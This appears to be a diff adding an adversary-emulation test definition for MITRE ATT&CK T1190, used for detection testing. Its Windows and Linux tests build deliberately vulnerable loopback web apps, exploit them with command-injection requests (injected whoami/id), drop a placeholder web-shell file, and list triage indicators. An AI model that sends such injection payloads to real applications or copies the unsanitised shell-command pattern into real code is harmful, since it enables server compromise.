@@ -1,0 +1,186 @@
+attack_technique: T1190
+display_name: Exploit Public-Facing Application
+tactics:
+  - initial-access
+description: Adversaries exploit weaknesses in internet-facing applications (web apps, VPNs, file transfer servers)
+  to run code on them and gain an initial foothold.
+defenses:
+  - Patching and attack-surface management for internet-facing systems; a WAF in front of web apps.
+  - Alerting on web server processes spawning shells or writing into web roots.
+tests:
+  - id: 4fd6544d-db99-5988-9cf0-092b795200db
+    name: Command injection in a test web app exploited to run commands and drop a file (Windows)
+    description: 'Starts a deliberately vulnerable diagnostics web app on 127.0.0.1 (its ping page passes a parameter
+      straight into a cmd.exe command line), then exploits it with web requests: first injecting whoami, then writing
+      a placeholder ''web shell'' file into the app''s web root, the typical first foothold on an internet-facing
+      server. The app only listens on loopback and is stopped afterwards.'
+    source:
+      type: original
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      port:
+        description: Port on 127.0.0.1 for the vulnerable app.
+        type: integer
+        default: 18301
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1190"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory $d -Force | Out-Null
+        Set-Content "$d\vulnapp.ps1" @'
+        param([int]$Port, [string]$Out)
+        New-Item -ItemType Directory $Out -Force | Out-Null
+        Set-Location $Out
+        $l = New-Object Net.Sockets.TcpListener([Net.IPAddress]::Loopback, $Port)
+        $l.Start()
+        Set-Content (Join-Path $Out "ready") ""
+        while ($true) {
+          $c = $l.AcceptTcpClient()
+          try {
+            $s = $c.GetStream(); $rd = New-Object IO.StreamReader($s)
+            $line = $rd.ReadLine(); while (($h = $rd.ReadLine()) -ne "" -and $null -ne $h) { }
+            Add-Content (Join-Path $Out "access.log") $line
+            $path = ($line -split " ")[1]
+            $out = "SimTest diagnostics app"
+            if ($path -like "/diag/ping?host=*") {
+              $hostArg = [Uri]::UnescapeDataString(($path -split "host=", 2)[1])
+              # Deliberately vulnerable: the parameter goes straight into a cmd.exe command line.
+              $out = cmd.exe /c "ping -n 1 $hostArg" 2>&1 | Out-String
+            }
+            $b = [Text.Encoding]::UTF8.GetBytes($out)
+            $hb = [Text.Encoding]::ASCII.GetBytes("HTTP/1.1 200 OK`r`nContent-Length: $($b.Length)`r`nConnection: close`r`n`r`n")
+            $s.Write($hb, 0, $hb.Length); $s.Write($b, 0, $b.Length)
+          } catch { } finally { $c.Close() }
+        }
+        '@
+        $lp = Start-Process powershell.exe -ArgumentList "-NoProfile -ExecutionPolicy Bypass -File `"$d\vulnapp.ps1`" -Port #{port} -Out `"$d\webroot`"" -PassThru -WindowStyle Hidden
+        Set-Content "$d\listener.pid" $lp.Id
+        foreach ($i in 1..40) { if (Test-Path "$d\webroot\ready") { break }; Start-Sleep -Milliseconds 250 }
+        if (-not (Test-Path "$d\webroot\ready")) { Write-Error "the test listener did not start"; exit 1 }
+
+        try { $r1 = (Invoke-WebRequest -Uri "http://127.0.0.1:#{port}/diag/ping?host=127.0.0.1%26whoami" -UseBasicParsing -TimeoutSec 30).Content } catch { Write-Error "request failed: $_"; exit 1 }
+        Write-Output (($r1 -split "`n") | Select-Object -Last 3)
+        if ($r1 -notmatch [Regex]::Escape($env:USERNAME)) { Write-Error "the injection did not run whoami"; exit 1 }
+        try { Invoke-WebRequest -Uri "http://127.0.0.1:#{port}/diag/ping?host=127.0.0.1%26echo%20SimTest-web-shell-placeholder%3E%20shell.aspx" -UseBasicParsing -TimeoutSec 30 | Out-Null } catch { Write-Error "request failed: $_"; exit 1 }
+        if (-not (Test-Path "$d\webroot\shell.aspx")) { Write-Error "the file was not written"; exit 1 }
+        Write-Output "dropped by the web app process: $d\webroot\shell.aspx"
+        Stop-Process -Id (Get-Content "$d\listener.pid") -Force -ErrorAction SilentlyContinue
+        Get-Content "$d\webroot\access.log"
+        exit 0
+    success_criteria: The injected whoami runs inside the app and the app writes the dropped file into its web root.
+    cleanup:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1190"
+        Get-ChildItem $d -Filter *.pid -ErrorAction SilentlyContinue | ForEach-Object { Stop-Process -Id (Get-Content $_.FullName) -Force -ErrorAction SilentlyContinue }
+        Start-Sleep -Seconds 1
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        $d = "$env:TEMP\simtest-T1190"
+        if (Get-CimInstance Win32_Process -Filter "Name='powershell.exe'" | Where-Object { $_.CommandLine -like "*$d*" }) { exit 1 }
+        if (Test-Path $d) { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: Web server and application processes (httpd, nginx workers, w3wp.exe, java, python, node) spawning shells
+        or recon commands (sh -c, cmd.exe, whoami, id), writing new script files into the web root, and requests with
+        shell metacharacters (;, &, |, $()) in parameters in access logs or WAF alerts.
+      false_positives: Some apps legitimately call system tools; a web process running whoami or id, or writing to
+        its own web root, is the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1190/
+
+  - id: 5dce5567-521b-581f-b38d-342098a5fd1b
+    name: Command injection in a test web app exploited to run commands and drop a file
+    description: 'Starts a deliberately vulnerable diagnostics web app on 127.0.0.1 (its ping page passes a parameter
+      straight to the shell), then exploits it from outside with curl: first injecting id, then writing a placeholder
+      ''web shell'' file into the app''s web root, which is the typical first foothold on an internet-facing server.
+      The app only listens on loopback and is stopped afterwards.'
+    source:
+      type: original
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      port:
+        description: Port on 127.0.0.1 for the vulnerable app.
+        type: integer
+        default: 18301
+    dependencies:
+      - check: command -v python3 >/dev/null 2>&1 && command -v curl >/dev/null 2>&1
+        shell: sh
+        description: python3 (for the vulnerable app) and curl are installed
+    execute:
+      shell: sh
+      command: |
+        d=/tmp/simtest-T1190
+        rm -rf "$d"; mkdir -p "$d" || exit 1
+        cat > "$d/vulnapp.py" <<'PYEOF'
+        import http.server, os, subprocess, sys, urllib.parse
+        port, root = int(sys.argv[1]), sys.argv[2]
+        os.makedirs(root, exist_ok=True)
+        class H(http.server.BaseHTTPRequestHandler):
+            def do_GET(self):
+                u = urllib.parse.urlparse(self.path)
+                q = urllib.parse.parse_qs(u.query)
+                if u.path == "/diag/ping":
+                    host = q.get("host", ["127.0.0.1"])[0]
+                    # Deliberately vulnerable: the parameter goes straight into a shell command.
+                    r = subprocess.run("ping -c 1 " + host, shell=True, cwd=root, capture_output=True, text=True, timeout=20)
+                    out = r.stdout + r.stderr
+                else:
+                    out = "SimTest diagnostics app"
+                b = out.encode()
+                self.send_response(200); self.send_header("Content-Length", str(len(b))); self.end_headers(); self.wfile.write(b)
+            def log_message(self, fmt, *args):
+                open(os.path.join(root, "access.log"), "a").write(self.requestline + "\n")
+        srv = http.server.HTTPServer(("127.0.0.1", port), H)
+        open(os.path.join(root, "ready"), "w").close()
+        srv.serve_forever()
+        PYEOF
+        ( python3 "$d/vulnapp.py" "#{port}" "$d/webroot" > "$d/webroot.log" 2>&1 < /dev/null & echo $! > "$d/listener.pid" )
+        i=0; while [ ! -f "$d/webroot/ready" ] && [ $i -lt 40 ]; do sleep 0.25; i=$((i+1)); done
+        [ -f "$d/webroot/ready" ] || { echo "the test listener did not start"; cat "$d/webroot.log"; exit 1; }
+
+        r1=$(curl -fsS --max-time 30 "http://127.0.0.1:#{port}/diag/ping?host=127.0.0.1%3Bid") || exit 1
+        echo "$r1" | tail -n 2
+        echo "$r1" | grep -q "uid=" || { echo "the injection did not run id"; exit 1; }
+        curl -fsS --max-time 30 "http://127.0.0.1:#{port}/diag/ping?host=127.0.0.1%3Becho%20SimTest-web-shell-placeholder%20%3E%20shell.php" > /dev/null || exit 1
+        [ -f "$d/webroot/shell.php" ] || { echo "the file was not written"; exit 1; }
+        echo "dropped by the web app process: $d/webroot/shell.php ($(cat "$d/webroot/shell.php"))"
+        kill "$(cat "$d/listener.pid")" 2>/dev/null
+        cat "$d/webroot/access.log"
+    success_criteria: The injected id runs inside the app and the app writes the dropped file into its web root.
+    cleanup:
+      shell: sh
+      command: |
+        d=/tmp/simtest-T1190
+        for f in "$d"/*.pid; do [ -f "$f" ] && kill "$(cat "$f")" 2>/dev/null; done
+        sleep 1
+        rm -rf "$d"
+      verify: '[ ! -e /tmp/simtest-T1190 ]'
+    analyst_notes:
+      triage: Web server and application processes (httpd, nginx workers, w3wp.exe, java, python, node) spawning shells
+        or recon commands (sh -c, cmd.exe, whoami, id), writing new script files into the web root, and requests with
+        shell metacharacters (;, &, |, $()) in parameters in access logs or WAF alerts.
+      false_positives: Some apps legitimately call system tools; a web process running whoami or id, or writing to
+        its own web root, is the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1190/
